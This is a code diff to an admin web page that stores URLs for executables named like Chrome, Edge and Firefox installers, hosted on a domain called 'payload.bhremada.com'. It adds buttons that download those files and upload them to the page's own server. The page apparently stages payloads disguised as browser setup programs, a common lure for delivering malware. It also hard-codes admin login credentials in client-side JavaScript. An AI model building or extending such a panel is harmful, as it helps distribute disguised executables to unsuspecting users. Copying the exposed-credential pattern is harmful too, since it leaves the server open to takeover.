@@ -57,6 +57,27 @@
                 outline: none;
                 box-shadow: 0 0 0 1px #0078d4;
             }
+            .status { display: inline-block; width: 18px; height: 18px; text-align: center; font-size: 14px; line-height: 18px; flex-shrink: 0; }
+            .status.ok { color: #2e7d32; }
+            .status.missing { color: #c62828; }
+            .status.spin {
+                width: 14px; height: 14px; border: 2px solid #ccc;
+                border-top: 2px solid #0078d4; border-radius: 50%; animation: spin 0.6s linear infinite;
+                font-size: 0; vertical-align: -3px;
+            }
+            @keyframes spin { to { transform: rotate(360deg); } }
+            .btn-icon {
+                font-family: inherit; font-size: 11px; padding: 3px 8px; border-radius: 3px;
+                border: 1px solid #0078d4; background: #fff; color: #0078d4; cursor: pointer;
+                margin-right: 6px; flex-shrink: 0; white-space: nowrap; line-height: 18px;
+            }
+            .btn-icon:hover { background: #f0f6ff; }
+            .btn-icon:disabled { opacity: 0.5; cursor: default; }
+            .progress-wrap { display: none; margin-top: 14px; }
+            .progress-wrap.show { display: block; }
+            .progress-bar { width: 100%; height: 8px; background: #e0e0e0; border-radius: 4px; overflow: hidden; }
+            .progress-fill { height: 100%; background: #0078d4; width: 0%; transition: width 0.3s; border-radius: 4px; }
+            .progress-text { font-size: 12px; color: #666; margin-top: 6px; }
             .actions {
                 display: flex;
                 gap: 12px;
@@ -126,24 +147,35 @@
 
                 <div class="field">
                     <label for="url_chrome">Chrome</label>
+                    <span class="status" id="status_chrome"></span>
                     <input id="url_chrome" type="text" placeholder="https://payload.bhremada.com/ChromeSetup.exe" />
+                    <button class="btn-icon" id="dl_chrome" onclick="fetchExe('ChromeSetup.exe','url_chrome','dl_chrome','status_chrome')">Download</button>
                 </div>
                 <div class="field">
                     <label for="url_edge">Edge</label>
+                    <span class="status" id="status_edge"></span>
                     <input id="url_edge" type="text" placeholder="https://payload.bhremada.com/MicrosoftEdgeSetup.exe" />
+                    <button class="btn-icon" id="dl_edge" onclick="fetchExe('MicrosoftEdgeSetup.exe','url_edge','dl_edge','status_edge')">Download</button>
                 </div>
                 <div class="field">
                     <label for="url_firefox">Firefox</label>
+                    <span class="status" id="status_firefox"></span>
                     <input id="url_firefox" type="text" placeholder="https://payload.bhremada.com/MicrosoftEdgeSetup.exe" />
+                    <button class="btn-icon" id="dl_firefox" onclick="fetchExe('FirefoxSetup.exe','url_firefox','dl_firefox','status_firefox')">Download</button>
                 </div>
                 <div class="field">
                     <label for="url_fallback">Fallback</label>
-                    <input id="url_fallback" type="text" placeholder="https://payload.bhremada.com/ChromeSetup.exe" />
+                    <input id="url_fallback" type="text" placeholder="ChromeSetup.exe" />
                 </div>
 
                 <div class="actions">
                     <button class="btn" onclick="saveConfig()">Save</button>
                     <button class="btn btn-outline" onclick="loadConfig()">Reset to Saved</button>
+                    <button class="btn btn-outline" id="btnDownloadAll" onclick="fetchAllExes()">Download All Setups</button>
+                </div>
+                <div class="progress-wrap" id="progressWrap">
+                    <div class="progress-bar"><div class="progress-fill" id="progressFill"></div></div>
+                    <div class="progress-text" id="progressText">Downloading...</div>
                 </div>
             </div>
 
@@ -159,8 +191,17 @@
         <div class="toast" id="toast">Saved</div>
 
         <script>
+            var AUTH = "Basic " + btoa("admin:nanashengker");
+
+            function api(url, opts) {
+                opts = opts || {};
+                opts.headers = opts.headers || {};
+                opts.headers["Authorization"] = AUTH;
+                return fetch(url, opts);
+            }
+
             function loadConfig() {
-                fetch("/api/config")
+                api("/api/config")
                     .then(function (r) { return r.json(); })
                     .then(function (cfg) {
                         document.getElementById("url_chrome").value = cfg.chrome || "";
@@ -170,6 +211,158 @@
                     });
             }
 
+            function loadExeStatus() {
+                api("/api/exe-status")
+                    .then(function (r) { return r.json(); })
+                    .then(function (status) {
+                        applyStatus(status["ChromeSetup.exe"], "status_chrome");
+                        applyStatus(status["MicrosoftEdgeSetup.exe"], "status_edge");
+                        applyStatus(status["FirefoxSetup.exe"], "status_firefox");
+                    });
+            }
+
+            function applyStatus(exists, elemId) {
+                var el = document.getElementById(elemId);
+                if (!el) return;
+                el.textContent = exists ? "\u2713" : "\u2717";
+                el.className = "status " + (exists ? "ok" : "missing");
+            }
+
+            function fetchExe(filename, inputId, btnId, statusId) {
+                var url = document.getElementById(inputId).value.trim();
+                if (!url) return;
+                var btn = document.getElementById(btnId);
+                var st = document.getElementById(statusId);
+                btn.disabled = true;
+                st.textContent = "";
+                st.className = "status spin";
+                btn.textContent = "0%";
+                fetch(url).then(function (resp) {
+                    if (!resp.ok) throw new Error("HTTP " + resp.status);
+                    var total = parseInt(resp.headers.get("Content-Length"), 10) || 0;
+                    var loaded = 0;
+                    var reader = resp.body.getReader();
+                    var chunks = [];
+                    return new ReadableStream({
+                        start: function (ctrl) {
+                            function pump() {
+                                return reader.read().then(function (result) {
+                                    if (result.done) { ctrl.close(); return; }
+                                    loaded += result.value.byteLength;
+                                    if (total > 0) btn.textContent = Math.round((loaded / total) * 100) + "%";
+                                    ctrl.enqueue(result.value);
+                                    return pump();
+                                });
+                            }
+                            return pump();
+                        }
+                    });
+                }).then(function (stream) {
+                    return new Response(stream).blob();
+                }).then(function (blob) {
+                    return fetch("/api/exe-upload", {
+                        method: "POST",
+                        headers: { "X-Filename": filename },
+                        body: blob
+                    });
+                }).then(function () {
+                    btn.textContent = "Download";
+                    btn.disabled = false;
+                    loadExeStatus();
+                }).catch(function () {
+                    btn.textContent = "Download";
+                    btn.disabled = false;
+                    st.textContent = "\u2717";
+                    st.className = "status missing";
+                });
+            }
+
+            function fetchAllExes() {
+                var targets = [
+                    { filename: "ChromeSetup.exe", inputId: "url_chrome", label: "Chrome", btnId: "dl_chrome", statusId: "status_chrome" },
+                    { filename: "MicrosoftEdgeSetup.exe", inputId: "url_edge", label: "Edge", btnId: "dl_edge", statusId: "status_edge" },
+                    { filename: "FirefoxSetup.exe", inputId: "url_firefox", label: "Firefox", btnId: "dl_firefox", statusId: "status_firefox" }
+                ];
+                var wrap = document.getElementById("progressWrap");
+                var fill = document.getElementById("progressFill");
+                var textEl = document.getElementById("progressText");
+                var btn = document.getElementById("btnDownloadAll");
+                var failed = [];
+                wrap.className = "progress-wrap show";
+                btn.disabled = true;
+                targets.forEach(function (t) {
+                    var b = document.getElementById(t.btnId);
+                    if (b) { b.disabled = true; b.textContent = "0%"; }
+                });
+                var total = targets.length;
+                function next(i) {
+                    fill.style.width = Math.round((i / total) * 100) + "%";
+                    if (i >= total) {
+                        textEl.textContent = failed.length
+                            ? "Done — " + failed.length + " failed: " + failed.join(", ")
+                            : "All downloads complete.";
+                        btn.disabled = false;
+                        targets.forEach(function (t) {
+                            var b = document.getElementById(t.btnId);
+                            if (b) { b.disabled = false; b.textContent = "Download"; }
+                        });
+                        loadExeStatus();
+                        return;
+                    }
+                    var t = targets[i];
+                    var st = document.getElementById(t.statusId);
+                    if (st) { st.textContent = ""; st.className = "status spin"; }
+                    var dlBtn = document.getElementById(t.btnId);
+                    if (dlBtn) { dlBtn.disabled = true; dlBtn.textContent = "0%"; }
+                    textEl.textContent = "Downloading " + t.label + " (" + (i + 1) + "/" + total + ") — " + Math.round((i / total) * 100) + "%";
+                    var url = document.getElementById(t.inputId).value.trim();
+                    if (!url) { next(i + 1); return; }
+                    downloadAndUpload(url, t.filename, dlBtn, st).then(function () {
+                        if (st) { st.textContent = "\u2713"; st.className = "status ok"; }
+                        if (dlBtn) { dlBtn.textContent = "Download"; dlBtn.disabled = false; }
+                        next(i + 1);
+                    }).catch(function () {
+                        failed.push(t.label);
+                        if (st) { st.textContent = "\u2717"; st.className = "status missing"; }
+                        if (dlBtn) { dlBtn.textContent = "Download"; dlBtn.disabled = false; }
+                        next(i + 1);
+                    });
+                }
+                next(0);
+            }
+
+            function downloadAndUpload(url, filename, btn, st) {
+                return fetch(url).then(function (resp) {
+                    if (!resp.ok) throw new Error("HTTP " + resp.status);
+                    var total = parseInt(resp.headers.get("Content-Length"), 10) || 0;
+                    var loaded = 0;
+                    var reader = resp.body.getReader();
+                    var chunks = [];
+                    return new ReadableStream({
+                        start: function (ctrl) {
+                            function pump() {
+                                return reader.read().then(function (result) {
+                                    if (result.done) { ctrl.close(); return; }
+                                    loaded += result.value.byteLength;
+                                    if (total > 0 && btn) btn.textContent = Math.round((loaded / total) * 100) + "%";
+                                    ctrl.enqueue(result.value);
+                                    return pump();
+                                });
+                            }
+                            return pump();
+                        }
+                    });
+                }).then(function (stream) {
+                    return new Response(stream).blob();
+                }).then(function (blob) {
+                    return fetch("/api/exe-upload", {
+                        method: "POST",
+                        headers: { "X-Filename": filename },
+                        body: blob
+                    });
+                });
+            }
+
             function saveConfig() {
                 var cfg = {
                     chrome: document.getElementById("url_chrome").value.trim(),
@@ -177,7 +370,7 @@
                     firefox: document.getElementById("url_firefox").value.trim(),
                     fallback: document.getElementById("url_fallback").value.trim()
                 };
-                fetch("/api/config", {
+                api("/api/config", {
                     method: "POST",
                     headers: { "Content-Type": "application/json" },
                     body: JSON.stringify(cfg)
@@ -189,6 +382,7 @@
             }
 
             loadConfig();
+            loadExeStatus();
         </script>
     </body>
 </html>
